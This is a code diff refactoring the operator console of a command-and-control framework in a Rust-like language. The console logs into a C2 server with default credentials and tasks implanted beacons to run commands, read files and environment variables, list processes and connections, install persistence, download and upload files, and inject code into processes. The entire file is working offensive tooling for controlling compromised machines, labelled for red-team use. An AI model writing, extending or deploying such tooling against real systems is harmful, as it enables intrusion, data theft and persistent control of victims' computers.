@@ -1,40 +1,8 @@
 // Multi-player C2 operator console (line protocol client).
 namespace c2.operator
 
-fn parse_u64_or(s: str, fallback: u64) -> u64 {
-    let v = std.num.parse_u64(s) catch { _ => { return fallback } }
-    v
-}
-
-fn arg_value(args: Vec<str>, name: str, fallback: str) -> str {
-    for i in 0..args.len() {
-        if args[i] == name && i + 1 < args.len() {
-            return args[i + 1].clone()
-        }
-    }
-    fallback.clone()
-}
-
-fn b64enc(data: [u8]) -> str {
-    std.enc.base64_str(data, std.enc.Base64.Standard)
-}
-
-fn b64dec(s: str) -> Vec<u8> {
-    if s.len() == 0 || s == "-" { return Vec.new<u8>() }
-    let bs = std.bytes.of_str(s)
-    std.enc.base64_decode_vec(bs.view_of(), std.enc.Base64.Standard) catch { _ => Vec.new<u8>() }
-}
-
-
-fn has_flag(args: Vec<str>, name: str) -> bool {
-    for a in args {
-        if a == name { return true }
-    }
-    false
-}
-
 fn pad_right(s: str, width: u64) -> str {
-    let b = std.bytes.Bytes.with_capacity(width + 4)
+    let b = std.text.Builder.new()
     b.push_str(s)
     let n = s.len()
     if n < width {
@@ -44,29 +12,29 @@ fn pad_right(s: str, width: u64) -> str {
             i += 1
         }
     }
-    b.to_str() catch { _ => s.clone() }
+    b.finish()
 }
 
 fn style_event(ev: str) -> str {
-    if ev.starts_with("checkin ") { return "\x1b[32m● ${ev}\x1b[0m".clone() }
-    if ev.starts_with("offline ") { return "\x1b[31m○ ${ev}\x1b[0m".clone() }
-    if ev.starts_with("task ") { return "\x1b[91m▶ ${ev}\x1b[0m".clone() }
-    if ev.starts_with("result ") { return "\x1b[35m✔ ${ev}\x1b[0m".clone() }
-    if ev.starts_with("operator ") { return "\x1b[33m◆ ${ev}\x1b[0m".clone() }
-    "\x1b[2m· ${ev}\x1b[0m".clone()
+    if ev.starts_with("checkin ") { return "\x1b[32m● ${ev}\x1b[0m" }
+    if ev.starts_with("offline ") { return "\x1b[31m○ ${ev}\x1b[0m" }
+    if ev.starts_with("task ") { return "\x1b[91m▶ ${ev}\x1b[0m" }
+    if ev.starts_with("result ") { return "\x1b[35m✔ ${ev}\x1b[0m" }
+    if ev.starts_with("operator ") { return "\x1b[33m◆ ${ev}\x1b[0m" }
+    "\x1b[2m· ${ev}\x1b[0m"
 }
 
 fn style_task(line: str, pretty: bool) -> str {
-    if !pretty { return "$line\n".clone() }
+    if !pretty { return "$line\n" }
     let p = line.split("|")
     if p.len() >= 9 {
-        let state = parse_u64_or(p[3], 0u64)
+        let state = c2.cli.u64_or(p[3], 0u64)
         let stxt = if state == 2 { "\x1b[32mdone  \x1b[0m" } else if state == 1 { "\x1b[33msent  \x1b[0m" } else { "\x1b[2mqueued\x1b[0m" }
         let op = pad_right(p[2], 10)
         let by = pad_right(p[5], 8)
-        "  \x1b[2m#${pad_right(p[1], 4)}\x1b[0m ${op} ${stxt}  \x1b[2mby\x1b[0m ${by} \x1b[2mstatus=${p[4]} out=${p[8]}B\x1b[0m\n".clone()
+        "  \x1b[2m#${pad_right(p[1], 4)}\x1b[0m ${op} ${stxt}  \x1b[2mby\x1b[0m ${by} \x1b[2mstatus=${p[4]} out=${p[8]}B\x1b[0m\n"
     } else {
-        "  $line\n".clone()
+        "  $line\n"
     }
 }
 
@@ -125,7 +93,11 @@ fn send_line(raw: i32, line: str) needs { std.sys.Net, std.os.Libc } fails { std
 
 fn recv_into(raw: i32, mut buf: std.bytes.Bytes, max: u64) -> bool needs { std.sys.Net, std.os.Libc } {
     let fd = std.os.from_raw(raw)
-    let res: Option<u64> = try { .Some(std.sys.Net.recv_upto(fd, mut buf, max)?) } catch { _ => .None }
+    let res: Option<u64> = try {
+        .Some(std.sys.Net.recv_upto(fd, mut buf, max)?)
+    } catch {
+        std.sys.IoError { .. } => .None,
+    }
     let _ = std.os.into_raw(move fd)
     match res {
         .Some(n) => n > 0,
@@ -139,9 +111,9 @@ fn take_line(mut buf: std.bytes.Bytes) -> Option<str> {
     let nl = std.bytes.find_byte(buf, 0, n, '\n')
     if nl == n { return .None }
     let span = std.bytes.Span { off: 0u32, len: nl.to_u32() }
-    let line = try { std.bytes.to_str(buf.view_span(span))?.trim_end() } catch { _ => "" }
+    let line = (c2.codec.utf8(buf.view_span(span)) ?? "").trim_end()
     buf.consume(nl + 1)
-    .Some(line.clone())
+    .Some(line)
 }
 
 fn read_line(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, timeout_ns: u64) -> Option<str> needs { std.sys.Net, std.sys.Poll, std.os.Libc } {
@@ -150,15 +122,15 @@ fn read_line(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, timeo
     let pe = Vec.new<std.sys.PollEvent>()
     loop {
         pe.clear()
-        let _ = std.sys.Poll.wait(mut poll, mut pe, .Some(timeout_ns)) catch { _ => { return .None } }
-        let mut_got: bool = false
+        let _ = std.sys.Poll.wait(mut poll, mut pe, .Some(timeout_ns)) catch { std.sys.IoError { .. } => return .None }
+        let got: bool = false
         for ev in pe {
             if ev.token.raw == 2 {
                 if !recv_into(raw, mut buf, 8192) { return .None }
-                mut_got = true
+                got = true
             }
         }
-        if !mut_got { return .None }
+        if !got { return .None }
         let l = take_line(mut buf)
         if l is .Some(x) { return .Some(x) }
     }
@@ -185,13 +157,17 @@ fn next_response(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, t
 }
 
 fn show_output(out: Vec<u8>) needs { std.sys.Stdio } fails { std.sys.IoError } {
-    let txt: Option<str> = try { .Some(std.text.from_utf8(out.clone())?) } catch { _ => .None }
+    let txt: Option<str> = try {
+        .Some(std.text.from_utf8(out)?)
+    } catch {
+        std.Malformed { .. } => .None,
+    }
     match txt {
         .Some(s) => {
             std.sys.Stdio.write_out(s)?
             if !s.ends_with("\n") { std.sys.Stdio.write_out("\n")? }
         },
-        .None => std.sys.Stdio.write_out("[binary ${out.len()} bytes base64=${b64enc(out.view_of())}]\n")?,
+        .None => std.sys.Stdio.write_out("[binary ${out.len()} bytes base64=${c2.codec.b64_encode(out.view_of())}]\n")?,
     }
 }
 
@@ -211,6 +187,35 @@ fn print_beacons(line: str, pretty: bool) needs { std.sys.Stdio } fails { std.sy
     }
 }
 
+fn show_wait_result(line: str, pretty: bool) needs { std.sys.Stdio } fails { std.sys.IoError } {
+    let p = line.split(" ")
+    if p.len() < 5 { return }
+    let out = c2.codec.b64_decode(p[4])
+    if pretty {
+        let stcol = if p[3] == "0" { "\x1b[32m" } else { "\x1b[31m" }
+        std.sys.Stdio.write_out("  \x1b[2m┌─ result #${p[1]} · ${stcol}status ${p[3]}\x1b[0m\x1b[2m · ${out.len()} B\x1b[0m\n")?
+        show_output(out)?
+        std.sys.Stdio.write_out("  \x1b[2m└─\x1b[0m\n")?
+    } else {
+        show_output(out)?
+    }
+}
+
+fn show_query_result(line: str, pretty: bool) needs { std.sys.Stdio } fails { std.sys.IoError } {
+    let p = line.split(" ")
+    if p.len() < 5 { return }
+    let out = c2.codec.b64_decode(p[4])
+    if pretty {
+        let stcol = if p[3] == "0" { "\x1b[32m" } else { "\x1b[31m" }
+        std.sys.Stdio.write_out("  \x1b[2m┌─ result #${p[1]} · ${stcol}state ${p[2]} status ${p[3]}\x1b[0m\x1b[2m · ${out.len()} B\x1b[0m\n")?
+        if p[2] == "2" { show_output(out)? }
+        std.sys.Stdio.write_out("  \x1b[2m└─\x1b[0m\n")?
+    } else {
+        std.sys.Stdio.write_out("task ${p[1]} state=${p[2]} status=${p[3]}\n")?
+        if p[2] == "2" { show_output(out)? }
+    }
+}
+
 fn wait_task(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, task_id: u64, pretty: bool) needs { std.sys.Net, std.sys.Poll, std.sys.Stdio, std.sys.Clock, std.os.Libc } fails { std.sys.IoError } {
     loop {
         send_line(raw, "RESULT $task_id")?
@@ -219,20 +224,9 @@ fn wait_task(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, task_
             .Some(l) => {
                 if l.starts_with("RESULT ") {
                     let p = l.split(" ")
-                    if p.len() >= 5 {
-                        let state = parse_u64_or(p[2], 0u64)
-                        if state == 2 {
-                            let out = b64dec(p[4])
-                            if pretty {
-                                let stcol = if p[3] == "0" { "\x1b[32m" } else { "\x1b[31m" }
-                                std.sys.Stdio.write_out("  \x1b[2m┌─ result #${p[1]} · ${stcol}status ${p[3]}\x1b[0m\x1b[2m · ${out.len()} B\x1b[0m\n")?
-                                show_output(out)?
-                                std.sys.Stdio.write_out("  \x1b[2m└─\x1b[0m\n")?
-                            } else {
-                                show_output(out)?
-                            }
-                            return
-                        }
+                    if p.len() >= 5 && c2.cli.u64_or(p[2], 0u64) == 2 {
+                        show_wait_result(l, pretty)?
+                        return
                     }
                 } else {
                     std.sys.Stdio.write_out("$l\n")?
@@ -244,28 +238,36 @@ fn wait_task(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, task_
     }
 }
 
-fn do_task(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, beacon_id: u64, op: str, a1: [u8], a2: [u8], wait: bool, pretty: bool) needs { std.sys.Net, std.sys.Poll, std.sys.Stdio, std.sys.Clock, std.os.Libc } fails { std.sys.IoError } {
-    let line = "TASK $beacon_id $op ${b64enc(a1)} ${b64enc(a2)}"
+fn send_task(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, beacon_id: u64, op: str, a1: [u8], a2: [u8], pretty: bool) -> Option<u64> needs { std.sys.Net, std.sys.Poll, std.sys.Stdio, std.os.Libc } fails { std.sys.IoError } {
+    let line = "TASK $beacon_id $op ${c2.codec.b64_encode(a1)} ${c2.codec.b64_encode(a2)}"
     send_line(raw, line)?
     let resp = next_response(raw, mut poll, mut buf, 5_000_000_000u64, pretty)?
     match resp {
         .Some(l) => {
             if l.starts_with("TASK ") {
                 let p = l.split(" ")
-                let tid = parse_u64_or(p[1], 0u64)
+                let tid = c2.cli.u64_or(p[1], 0u64)
                 if pretty {
                     std.sys.Stdio.write_out("  \x1b[91m↳\x1b[0m \x1b[2mtask #$tid queued\x1b[0m\n")?
                 } else {
                     std.sys.Stdio.write_out("task $tid queued\n")?
                 }
-                if wait {
-                    wait_task(raw, mut poll, mut buf, tid, pretty)?
-                }
-            } else {
-                std.sys.Stdio.write_out("$l\n")?
+                return .Some(tid)
             }
+            std.sys.Stdio.write_out("$l\n")?
+            return .None
         },
-        .None => std.sys.Stdio.write_out("no response from server\n")?,
+        .None => {
+            std.sys.Stdio.write_out("no response from server\n")?
+            return .None
+        },
+    }
+}
+
+fn do_task(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, beacon_id: u64, op: str, a1: [u8], a2: [u8], pretty: bool) needs { std.sys.Net, std.sys.Poll, std.sys.Stdio, std.sys.Clock, std.os.Libc } fails { std.sys.IoError } {
+    let tid = send_task(raw, mut poll, mut buf, beacon_id, op, a1, a2, pretty)?
+    if tid is .Some(id) {
+        wait_task(raw, mut poll, mut buf, id, pretty)?
     }
 }
 
@@ -281,7 +283,7 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
     if parts.len() == 0 { return false }
     let cmd = parts[0].clone()
     if cmd == "quit" || cmd == "exit" {
-        let _ = send_line(raw, "QUIT") catch { _ => () }
+        let _ = send_line(raw, "QUIT") catch { std.sys.IoError { .. } => return true }
         return true
     } else if cmd == "help" {
         print_help(pretty)?
@@ -299,7 +301,7 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
                     if l.starts_with("B|") {
                         print_beacons(l, pretty)?
                     } else if pretty && l.starts_with("BEACONS ") {
-                        let n = parse_u64_or(l[8..], 0u64)
+                        let n = c2.cli.u64_or(l[8..], 0u64)
                         std.sys.Stdio.write_out("\n  \x1b[1mBEACONS\x1b[0m \x1b[2m($n)\x1b[0m\n")?
                         if n == 0 {
                             std.sys.Stdio.write_out("  \x1b[2mno beacons registered\x1b[0m\n")?
@@ -330,7 +332,7 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
                         }
                         ev_idx += 1
                     } else if pretty && l.starts_with("EVENTS ") {
-                        ev_total = parse_u64_or(l[7..], 0u64)
+                        ev_total = c2.cli.u64_or(l[7..], 0u64)
                         std.sys.Stdio.write_out("\n  \x1b[1mEVENTS\x1b[0m \x1b[2m(${ev_total})\x1b[0m\n")?
                     } else {
                         std.sys.Stdio.write_out("$l\n")?
@@ -363,19 +365,7 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
         match l_opt {
             .Some(l) => {
                 if l.starts_with("RESULT ") {
-                    let p = l.split(" ")
-                    if p.len() >= 5 {
-                        let out = b64dec(p[4])
-                        if pretty {
-                            let stcol = if p[3] == "0" { "\x1b[32m" } else { "\x1b[31m" }
-                            std.sys.Stdio.write_out("  \x1b[2m┌─ result #${p[1]} · ${stcol}state ${p[2]} status ${p[3]}\x1b[0m\x1b[2m · ${out.len()} B\x1b[0m\n")?
-                            if p[2] == "2" { show_output(out)? }
-                            std.sys.Stdio.write_out("  \x1b[2m└─\x1b[0m\n")?
-                        } else {
-                            std.sys.Stdio.write_out("task ${p[1]} state=${p[2]} status=${p[3]}\n")?
-                            if p[2] == "2" { show_output(out)? }
-                        }
-                    }
+                    show_query_result(l, pretty)?
                 } else {
                     std.sys.Stdio.write_out("$l\n")?
                 }
@@ -383,7 +373,7 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
             .None => { },
         }
     } else if cmd == "wait" && parts.len() >= 2 {
-        wait_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), pretty)?
+        wait_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), pretty)?
     } else if cmd == "raw" && parts.len() >= 2 {
         let raw_line = line.trim()[4..].clone()
         send_line(raw, raw_line)?
@@ -393,98 +383,86 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
             .None => { },
         }
     } else if cmd == "exec" && parts.len() >= 3 {
-        let bid = parse_u64_or(parts[1], 0u64)
+        let bid = c2.cli.u64_or(parts[1], 0u64)
         let b = std.bytes.Bytes.with_capacity(256)
         for i in 2..parts.len() {
             if i > 2 { b.push_byte(' ') }
             b.push_str(parts[i])
         }
-        do_task(raw, mut poll, mut buf, bid, "exec", b.view_of(), [], true, pretty)?
+        do_task(raw, mut poll, mut buf, bid, "exec", b.view_of(), [], pretty)?
     } else if cmd == "ls" && parts.len() >= 2 {
-        let bid = parse_u64_or(parts[1], 0u64)
-        let path = if parts.len() >= 3 { parts[2].clone() } else { ".".clone() }
-        do_task(raw, mut poll, mut buf, bid, "ls", std.bytes.of_str(path), [], true, pretty)?
+        let bid = c2.cli.u64_or(parts[1], 0u64)
+        let path = if parts.len() >= 3 { parts[2].clone() } else { "." }
+        do_task(raw, mut poll, mut buf, bid, "ls", std.bytes.of_str(path), [], pretty)?
     } else if cmd == "cat" && parts.len() >= 3 {
-        do_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), "cat", std.bytes.of_str(parts[2]), [], true, pretty)?
+        do_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), "cat", std.bytes.of_str(parts[2]), [], pretty)?
     } else if cmd == "sysinfo" && parts.len() >= 2 {
-        do_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), "sysinfo", [], [], true, pretty)?
+        do_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), "sysinfo", [], [], pretty)?
     } else if cmd == "ps" && parts.len() >= 2 {
-        do_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), "ps", [], [], true, pretty)?
+        do_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), "ps", [], [], pretty)?
     } else if cmd == "netstat" && parts.len() >= 2 {
-        do_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), "netstat", [], [], true, pretty)?
+        do_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), "netstat", [], [], pretty)?
     } else if cmd == "env" && parts.len() >= 2 {
-        do_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), "env", [], [], true, pretty)?
+        do_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), "env", [], [], pretty)?
     } else if cmd == "persist" && parts.len() >= 2 {
-        do_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), "persist", [], [], true, pretty)?
+        do_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), "persist", [], [], pretty)?
     } else if cmd == "exit-beacon" && parts.len() >= 2 {
-        do_task(raw, mut poll, mut buf, parse_u64_or(parts[1], 0u64), "exit", [], [], false, pretty)?
+        let _ = send_task(raw, mut poll, mut buf, c2.cli.u64_or(parts[1], 0u64), "exit", [], [], pretty)?
     } else if cmd == "sleep" && parts.len() >= 3 {
-        let bid = parse_u64_or(parts[1], 0u64)
-        let ms = if parts.len() >= 4 { parts[3].clone() } else { "20".clone() }
-        do_task(raw, mut poll, mut buf, bid, "sleep", std.bytes.of_str(parts[2]), std.bytes.of_str(ms), true, pretty)?
+        let bid = c2.cli.u64_or(parts[1], 0u64)
+        let ms = if parts.len() >= 4 { parts[3].clone() } else { "20" }
+        do_task(raw, mut poll, mut buf, bid, "sleep", std.bytes.of_str(parts[2]), std.bytes.of_str(ms), pretty)?
     } else if cmd == "download" && parts.len() >= 3 {
-        let bid = parse_u64_or(parts[1], 0u64)
+        let bid = c2.cli.u64_or(parts[1], 0u64)
         let remote = parts[2].clone()
         let local = if parts.len() >= 4 { parts[3].clone() } else { base_name(remote) }
-        send_line(raw, "TASK $bid download ${b64enc(std.bytes.of_str(remote))} -")?
-        let resp = next_response(raw, mut poll, mut buf, 5_000_000_000u64, pretty)?
-        match resp {
-            .Some(l) => {
-                if l.starts_with("TASK ") {
-                    let tid = parse_u64_or(l.split(" ")[1], 0u64)
-                    if pretty {
-                        std.sys.Stdio.write_out("  \x1b[91m↳\x1b[0m \x1b[2mtask #$tid queued\x1b[0m\n")?
-                    }
-                    loop {
-                        send_line(raw, "RESULT $tid")?
-                        let r_opt = next_response(raw, mut poll, mut buf, 5_000_000_000u64, pretty)?
-                        match r_opt {
-                            .Some(r) => {
-                                if r.starts_with("RESULT ") {
-                                    let p = r.split(" ")
-                                    if p.len() >= 5 && p[2] == "2" {
-                                        if p[3] == "0" {
-                                            let out = b64dec(p[4])
-                                            std.sys.Fs.write(local, out)?
-                                            if pretty {
-                                                std.sys.Stdio.write_out("  \x1b[32m✔ saved ${out.len()} bytes\x1b[0m \x1b[2m→\x1b[0m $local\n")?
-                                            } else {
-                                                std.sys.Stdio.write_out("saved ${out.len()} bytes to $local\n")?
-                                            }
-                                        } else {
-                                            show_output(b64dec(p[4]))?
-                                        }
-                                        break
+        let tid_opt = send_task(raw, mut poll, mut buf, bid, "download", std.bytes.of_str(remote), [], pretty)?
+        if tid_opt is .Some(tid) {
+            loop {
+                send_line(raw, "RESULT $tid")?
+                let r_opt = next_response(raw, mut poll, mut buf, 5_000_000_000u64, pretty)?
+                match r_opt {
+                    .Some(r) => {
+                        if r.starts_with("RESULT ") {
+                            let p = r.split(" ")
+                            if p.len() >= 5 && p[2] == "2" {
+                                if p[3] == "0" {
+                                    let out = c2.codec.b64_decode(p[4])
+                                    std.sys.Fs.write(local, out)?
+                                    if pretty {
+                                        std.sys.Stdio.write_out("  \x1b[32m✔ saved ${out.len()} bytes\x1b[0m \x1b[2m→\x1b[0m $local\n")?
+                                    } else {
+                                        std.sys.Stdio.write_out("saved ${out.len()} bytes to $local\n")?
                                     }
                                 } else {
-                                    std.sys.Stdio.write_out("$r\n")?
+                                    show_output(c2.codec.b64_decode(p[4]))?
                                 }
-                            },
-                            .None => { },
+                                break
+                            }
+                        } else {
+                            std.sys.Stdio.write_out("$r\n")?
                         }
-                        std.sys.Clock.sleep(std.time.millis(300))
-                    }
-                } else {
-                    std.sys.Stdio.write_out("$l\n")?
+                    },
+                    .None => { },
                 }
-            },
-            .None => std.sys.Stdio.write_out("no response\n")?,
+                std.sys.Clock.sleep(std.time.millis(300))
+            }
         }
     } else if cmd == "upload" && parts.len() >= 4 {
-        let bid = parse_u64_or(parts[1], 0u64)
+        let bid = c2.cli.u64_or(parts[1], 0u64)
         let local = parts[2].clone()
         let remote = parts[3].clone()
         let data = std.sys.Fs.read(local)?
-        do_task(raw, mut poll, mut buf, bid, "upload", std.bytes.of_str(remote), data, true, pretty)?
+        do_task(raw, mut poll, mut buf, bid, "upload", std.bytes.of_str(remote), data, pretty)?
     } else if cmd == "pic" && parts.len() >= 3 {
-        let bid = parse_u64_or(parts[1], 0u64)
+        let bid = c2.cli.u64_or(parts[1], 0u64)
         let data = std.sys.Fs.read(parts[2])?
-        do_task(raw, mut poll, mut buf, bid, "pic", data.view_of(), [], true, pretty)?
+        do_task(raw, mut poll, mut buf, bid, "pic", data.view_of(), [], pretty)?
     } else if cmd == "inject" && parts.len() >= 4 {
-        let bid = parse_u64_or(parts[1], 0u64)
+        let bid = c2.cli.u64_or(parts[1], 0u64)
         let pid = parts[2].clone()
         let data = std.sys.Fs.read(parts[3])?
-        do_task(raw, mut poll, mut buf, bid, "inject", std.bytes.of_str(pid), data, true, pretty)?
+        do_task(raw, mut poll, mut buf, bid, "inject", std.bytes.of_str(pid), data, pretty)?
     } else {
         if pretty {
             std.sys.Stdio.write_out("  \x1b[31m✖ unknown command\x1b[0m \x1b[1m$cmd\x1b[0m \x1b[2m(try help)\x1b[0m\n")?
@@ -495,15 +473,15 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
     false
 }
 
-pub fn main() fails { std.sys.IoError, std.Malformed, std.os.Errno } {
+pub fn main() fails { std.sys.IoError, std.Malformed } {
     provide { std.sys.Host, std.os.Libc } {
         let args = std.os.args()
-        let server = arg_value(args, "--server", "127.0.0.1:4001")
-        let user = arg_value(args, "--user", "admin")
-        let pass = arg_value(args, "--pass", "redteam")
-        let exec_arg = arg_value(args, "--exec", "")
-        let pretty = (exec_arg.len() == 0 || has_flag(args, "--pretty")) && !has_flag(args, "--no-color")
-        let prompt = if pretty { "\x1b[91m$user\x1b[0m \x1b[2m❯\x1b[0m ".clone() } else { "c2> ".clone() }
+        let server = c2.cli.value(args, "--server", "127.0.0.1:4001")
+        let user = c2.cli.value(args, "--user", "admin")
+        let pass = c2.cli.value(args, "--pass", "redteam")
+        let exec_arg = c2.cli.value(args, "--exec", "")
+        let pretty = (exec_arg.len() == 0 || c2.cli.has_flag(args, "--pretty")) && !c2.cli.has_flag(args, "--no-color")
+        let prompt = if pretty { "\x1b[91m$user\x1b[0m \x1b[2m❯\x1b[0m " } else { "c2> " }
 
         let addr = std.sys.SocketAddr.parse(server)?
         let fd = std.sys.Net.connect(addr, .None)?
@@ -573,7 +551,7 @@ pub fn main() fails { std.sys.IoError, std.Malformed, std.os.Errno } {
                         }
                     }
                 } else if ev.token.raw == 1 {
-                    let n = std.sys.Stdio.read_in(mut inbuf) catch { _ => 0u64 }
+                    let n = std.sys.Stdio.read_in(mut inbuf) catch { std.sys.IoError { .. } => 0u64 }
                     if n == 0 {
                         return
                     }
